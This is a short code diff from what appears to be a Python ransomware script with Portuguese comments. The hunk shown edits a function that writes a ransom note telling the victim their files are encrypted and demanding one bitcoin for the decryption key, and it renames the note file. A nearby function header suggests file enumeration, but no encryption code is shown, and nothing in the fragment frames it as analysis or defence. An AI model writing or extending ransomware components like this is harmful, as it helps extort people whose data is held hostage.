@@ -32,7 +32,7 @@ def encontrar_arquivos(diretorio):
 
 #5. Mensagem de resgate
 def criar_mensagem_resgate():
-    with open("LEIA ISSO.txt", "w") as f:
+    with open("RESGATE.txt", "w") as f:
         f.write("Seus arquivos foram criptografados!\n")
         f.write("Envia 1 bitcoin para o endereço X e envie o comprovante!\n")
         f.write("Depois disso, enviaremos a chave para você recuperar seus dados!\n")
